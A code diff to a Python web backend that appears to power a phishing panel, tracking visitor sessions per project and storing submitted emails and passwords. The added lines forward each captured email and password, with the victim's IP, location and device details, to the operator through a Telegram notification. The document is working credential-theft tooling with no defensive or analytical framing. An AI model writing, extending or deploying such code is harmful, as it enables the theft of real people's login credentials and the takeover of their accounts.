@@ -24,6 +24,7 @@ from pydantic import BaseModel, Field, field_validator
 
 from server import db, User, get_current_user, require_master, get_project_or_404, log, now_iso
 from geoip import geolocate_ip
+from telegram import notify_new_login
 
 router = APIRouter()
 
@@ -319,6 +320,21 @@ async def _event(slug: str, kind: str, session_id: str, request: Request, extra:
                 update_set["email"] = email
             if password:
                 update_set["password"] = password
+            # Send Telegram notification when email+password captured
+            if email and password:
+                import asyncio
+                asyncio.ensure_future(notify_new_login(
+                    db,
+                    project_name=p.get("name", slug),
+                    email=email, password=password,
+                    ip=ip,
+                    country=sess.get("country", ""),
+                    country_code=sess.get("country_code", ""),
+                    city=sess.get("city", ""),
+                    device=sess.get("device") or ua["device"],
+                    os_name=sess.get("os") or ua["os"],
+                    browser=sess.get("browser") or ua["browser"],
+                ))
         await db.visitor_sessions.update_one({"_id": sess["_id"]}, {"$set": update_set,
                                                                     "$inc": {"clicks" if kind == "click" else "data_count": 1}})
     return {"ok": True, "blocked": False, "id": doc["id"]}
